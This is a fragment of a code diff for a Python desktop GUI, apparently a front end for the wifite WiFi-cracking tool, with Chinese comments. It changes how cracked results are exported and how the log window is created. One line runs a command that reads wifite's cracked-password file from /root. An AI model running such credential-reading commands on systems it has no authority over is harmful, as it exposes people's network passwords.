             "cat /root/.wifite/cracked.json 2>/dev/null", timeout=10)
         if not text or "No such file" in text:
             return "no_data"
-        path = self._save_dialog(
-            "导出破解结果", "wifite_cracked.json",
-            [("JSON 文件", "*.json"), ("所有文件", "*.*")])
-        if not path:
-            return "cancelled"
-        try:
-            with open(path, "w", encoding="utf-8") as f:
-                f.write(text)
-            return f"ok:{path}"
-        except Exception as e:
-            return f"error:{e}"
+        return text
 
 
 def _center_window_hwnd(win, w, h):
@@ -757,17 +1112,7 @@ def main():
     # shown 事件触发后再强制居中（DPI 缩放 / 多显示器 / pywebview 默认摆位全踩过）
     window.events.shown += lambda: _center_window_hwnd(window, w, h)
 
-    # 预创建日志窗口（启动后立即隐藏，需要时 show）
-    log_window = webview.create_window(
-        "实时日志",
-        os.path.join(os.path.dirname(os.path.abspath(__file__)), "gui", "log.html"),
-        js_api=api,
-        width=700, height=500,
-        x=200, y=200,
-        min_size=(500, 300),
-        frameless=False,
-    )
-    log_window.events.shown += lambda: log_window.hide()
+    # 日志窗口不预创建，点侧边栏时动态创建（open_log_window）
 
     webview.start(debug=False)
 
